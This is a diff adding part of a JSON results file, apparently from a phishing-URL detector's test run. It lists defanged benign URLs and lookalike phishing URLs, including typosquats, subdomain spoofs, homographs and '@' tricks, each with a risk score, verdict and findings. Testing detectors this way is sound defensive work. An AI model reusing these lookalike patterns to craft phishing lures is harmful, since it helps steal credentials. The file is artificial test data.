+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 77,
+            "expected": "NORMAL",
+            "url": "hxxps://mvnrepository[.]com/artifact/com.squareup.okhttp3/okhttp",
+            "category": "dev_tools",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 78,
+            "expected": "NORMAL",
+            "url": "hxxps://gitlab[.]com/explore/projects",
+            "category": "dev_tools",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 79,
+            "expected": "NORMAL",
+            "url": "hxxps://bitbucket[.]org/product",
+            "category": "dev_tools",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 80,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]mayoclinic[.]org/patient-care-and-health-information",
+            "category": "health",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 81,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]webmd[.]com/a-to-z-guides/common-topics",
+            "category": "health",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 82,
+            "expected": "NORMAL",
+            "url": "hxxps://medlineplus[.]gov/druginformation.html",
+            "category": "health",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 83,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]tfl[.]gov[.]uk/plan-a-journey/",
+            "category": "transit",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 84,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]mta[.]info/maps",
+            "category": "transit",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 85,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]bart[.]gov/schedules",
+            "category": "transit",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 86,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]si[.]edu/visit",
+            "category": "museum",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 87,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]louvre[.]fr/en/visit",
+            "category": "museum",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 88,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]britishmuseum[.]org/visit",
+            "category": "museum",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 89,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]linkedin[.]com/login",
+            "category": "normal_login_path",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 90,
+            "expected": "NORMAL",
+            "url": "hxxps://discord[.]com/login",
+            "category": "normal_login_path",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 91,
+            "expected": "NORMAL",
+            "url": "hxxps://store[.]steampowered[.]com/login/",
+            "category": "normal_login_path",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 92,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]reddit[.]com/login/",
+            "category": "normal_login_path",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 93,
+            "expected": "NORMAL",
+            "url": "hxxps://portal[.]university-health[.]org/patient-login",
+            "category": "normal_login_path",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 94,
+            "expected": "NORMAL",
+            "url": "hxxps://get[.]videolan[.]org/vlc/download-windows.html",
+            "category": "normal_download_word",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 95,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]mozilla[.]org/en-US/firefox/download/thanks/",
+            "category": "normal_download_word",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 96,
+            "expected": "NORMAL",
+            "url": "hxxps://code[.]visualstudio[.]com/download",
+            "category": "normal_download_word",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 97,
+            "expected": "NORMAL",
+            "url": "hxxps://abc[.]xyz/investor/",
+            "category": "normal_modern_host",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 98,
+            "expected": "NORMAL",
+            "url": "hxxps://local-bakery-menu[.]vercel[.]app/menu",
+            "category": "normal_modern_host",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 99,
+            "expected": "NORMAL",
+            "url": "hxxps://park-city-events[.]netlify[.]app/schedule",
+            "category": "normal_modern_host",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 100,
+            "expected": "NORMAL",
+            "url": "hxxps://myportfolio[.]github[.]io/projects",
+            "category": "normal_modern_host",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 101,
+            "expected": "NORMAL",
+            "url": "hxxps://shop[.]eu[.]fashion-store[.]com/catalog/shoes?size=9&color=blue",
+            "category": "normal_subdomains",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 102,
+            "expected": "NORMAL",
+            "url": "hxxps://docs[.]api[.]payments-company[.]io/v2/webhooks",
+            "category": "normal_subdomains",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 103,
+            "expected": "NORMAL",
+            "url": "hxxp://neverssl[.]com/",
+            "category": "normal_plain_http",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 24,
+            "topFindings": [
+                "T4:Unencrypted HTTP Transport",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 104,
+            "expected": "NORMAL",
+            "url": "hxxps://toasttab[.]com/bistro-central/menu",
+            "category": "normal_qr_restaurant",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 105,
+            "expected": "NORMAL",
+            "url": "hxxps://parkmobile[.]io/zone/4021",
+            "category": "normal_qr_parking",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 106,
+            "expected": "PHISHING",
+            "url": "hxxps://paypa1-account-verify[.]xyz/signin",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.xyz)"
+            ]
+        },
+        {
+            "id": 107,
+            "expected": "PHISHING",
+            "url": "hxxps://micros0ft-support-login[.]top/auth",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 65,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L8:High-Abuse Top-Level Domain (.top)",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 108,
+            "expected": "PHISHING",
+            "url": "hxxps://arnazon-order-refund[.]click/claim",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 64,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.click)"
+            ]
+        },
+        {
+            "id": 109,
+            "expected": "PHISHING",
+            "url": "hxxps://g00gle-security-alert[.]tk/verify",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L8:High-Abuse Top-Level Domain (.tk)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 110,
+            "expected": "PHISHING",
+            "url": "hxxps://app1e-icloud-unlock[.]ml/confirm",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 64,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.ml)"
+            ]
+        },
+        {
+            "id": 111,
+            "expected": "PHISHING",
+            "url": "hxxps://chasse-online-banking[.]icu/login",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 44,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.icu)",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 112,
+            "expected": "PHISHING",
+            "url": "hxxps://binanse-wallet-claim[.]work/airdrop",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 48,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.work)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 113,
+            "expected": "PHISHING",
+            "url": "hxxps://coinbace-verify-pin[.]ga/oauth",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 48,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.ga)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 114,
+            "expected": "PHISHING",
+            "url": "hxxps://whatsap-web-session[.]cf/link-device",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.cf)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 115,
+            "expected": "PHISHING",
+            "url": "hxxps://hdfcbank-kyc-update[.]top/pan-verify",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.top)"
+            ]
+        },
+        {
+            "id": 116,
+            "expected": "PHISHING",
+            "url": "hxxps://icicibank-reward-claim[.]xyz/redeem",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 117,
+            "expected": "PHISHING",
+            "url": "hxxps://sbi-yono-unlock[.]click/kyc",
+            "category": "typosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 64,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.click)"
+            ]
+        },
+        {
+            "id": 118,
+            "expected": "PHISHING",
+            "url": "hxxps://paypal-resolution-center[.]info/webscr/login",
+            "category": "combosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 119,
+            "expected": "PHISHING",
+            "url": "hxxps://microsoft-365-password-expire[.]com/update",
+            "category": "combosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 120,
+            "expected": "PHISHING",
+            "url": "hxxps://apple-id-locked-verify[.]net/account",
+            "category": "combosquat",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 65,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "L6:High Hyphen / Digit Density in Domain"
+            ]
+        },
+        {
+            "id": 121,
+            "expected": "PHISHING",
+            "url": "hxxps://paypal[.]com[.]security-check[.]xyz/login",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 122,
+            "expected": "PHISHING",
+            "url": "hxxps://login[.]microsoft[.]com[.]session-renew[.]top/auth",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L2:Excessive Subdomain Depth",
+                "L8:High-Abuse Top-Level Domain (.top)"
+            ]
+        },
+        {
+            "id": 123,
+            "expected": "PHISHING",
+            "url": "hxxps://apple[.]icloud[.]com[.]findmy-verify[.]icu/signin",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L2:Excessive Subdomain Depth",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 124,
+            "expected": "PHISHING",
+            "url": "hxxps://chase[.]banking[.]verify-alerts[.]click/confirm",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 64,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.click)"
+            ]
+        },
+        {
+            "id": 125,
+            "expected": "PHISHING",
+            "url": "hxxps://amazon[.]orders[.]refund-claim[.]work/invoice",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 65,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.work)"
+            ]
+        },
+        {
+            "id": 126,
+            "expected": "PHISHING",
+            "url": "hxxps://accounts[.]google[.]com[.]oauth-token[.]tk/consent",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L2:Excessive Subdomain Depth",
+                "L8:High-Abuse Top-Level Domain (.tk)"
+            ]
+        },
+        {
+            "id": 127,
+            "expected": "PHISHING",
+            "url": "hxxps://hdfcbank[.]netbanking[.]kyc-portal[.]ml/otp",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 64,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.ml)"
+            ]
+        },
+        {
+            "id": 128,
+            "expected": "PHISHING",
+            "url": "hxxps://binance[.]com[.]withdraw-confirm[.]buzz/wallet",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 64,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.buzz)"
+            ]
+        },
+        {
+            "id": 129,
+            "expected": "PHISHING",
+            "url": "hxxps://whatsapp[.]com[.]backup-restore[.]monster/pin",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L8:High-Abuse Top-Level Domain (.monster)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 130,
+            "expected": "PHISHING",
+            "url": "hxxps://coinbase[.]pro[.]security-desk[.]ga/verify",
+            "category": "subdomain_spoof",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "L10:Brand Impersonation in Subdomain/Credential Path",
+                "L8:High-Abuse Top-Level Domain (.ga)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 131,
+            "expected": "PHISHING",
+            "url": "hxxps://pаypal-verify[.]xyz/login/confirm-pin",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.xyz)"
+            ]
+        },
+        {
+            "id": 132,
+            "expected": "PHISHING",
+            "url": "hxxps://microsоft-auth[.]com/signin",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 133,
+            "expected": "PHISHING",
+            "url": "hxxps://gооgle-accounts[.]net/security",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 134,
+            "expected": "PHISHING",
+            "url": "hxxps://аpple-id-support[.]com/unlock",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 135,
+            "expected": "PHISHING",
+            "url": "hxxps://chаse-alerts[.]org/verify",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 136,
+            "expected": "PHISHING",
+            "url": "hxxps://аmazon-prime-billing[.]net/update",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 137,
+            "expected": "PHISHING",
+            "url": "hxxps://binаnce-rewards[.]com/claim",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 138,
+            "expected": "PHISHING",
+            "url": "hxxps://pаypal[.]com/login",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 139,
+            "expected": "PHISHING",
+            "url": "hxxps://xn--80ak6aa92e[.]com/signin",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 140,
+            "expected": "PHISHING",
+            "url": "hxxps://ìmicrosft[.]org/auth/login",
+            "category": "homograph",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L11:IDN Homograph / Confusable Characters",
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 141,
+            "expected": "PHISHING",
+            "url": "hxxps://paypal.com@login-verify-session[.]top/oauth/token?otp=[REDACTED]",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.top)"
+            ]
+        },
+        {
+            "id": 142,
+            "expected": "PHISHING",
+            "url": "hxxps://google.com@credential-harvest[.]xyz/signin",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 143,
+            "expected": "PHISHING",
+            "url": "hxxps://apple.com@device-unlock-now[.]icu/auth",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L8:High-Abuse Top-Level Domain (.icu)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 144,
+            "expected": "PHISHING",
+            "url": "hxxps://chase.com@secure-account-fix[.]click/verify",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.click)"
+            ]
+        },
+        {
+            "id": 145,
+            "expected": "PHISHING",
+            "url": "hxxps://microsoft.com@o365-sso-portal[.]work/login",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L8:High-Abuse Top-Level Domain (.work)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 146,
+            "expected": "PHISHING",
+            "url": "hxxps://amazon.com@prime-refund-portal[.]ml/claim",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.ml)"
+            ]
+        },
+        {
+            "id": 147,
+            "expected": "PHISHING",
+            "url": "hxxps://sbi.co.in@yono-kyc-helpdesk[.]tk/otp",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.tk)"
+            ]
+        },
+        {
+            "id": 148,
+            "expected": "PHISHING",
+            "url": "hxxps://coinbase.com@wallet-sync-confirm[.]buzz/pin",
+            "category": "userinfo",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "L3:'@' Authority Confusion Trick",
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.buzz)"
+            ]
+        },
+        {
+            "id": 149,
+            "expected": "PHISHING",
+            "url": "hxxp://198[.]51[.]100[.]42:8080/login/bank-verify.php",
+            "category": "raw_ip",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 80,
+            "topFindings": [
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L5:Non-Standard Network Port",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 150,
+            "expected": "PHISHING",
+            "url": "hxxp://203[.]0[.]113[.]19/auth/signin.html",
+            "category": "raw_ip",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 76,
+            "topFindings": [
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L6:High Hyphen / Digit Density in Domain",
+                "T4:Unencrypted HTTP Transport"
+            ]
+        },
+        {
+            "id": 151,
+            "expected": "PHISHING",
+            "url": "hxxps://192[.]0[.]2[.]77/secure/wallet/confirm",
+            "category": "raw_ip",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 65,
+            "topFindings": [
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L7:Credential / Urgency Lure Keywords",
+                "L6:High Hyphen / Digit Density in Domain"
+            ]
+        },
+        {
+            "id": 152,
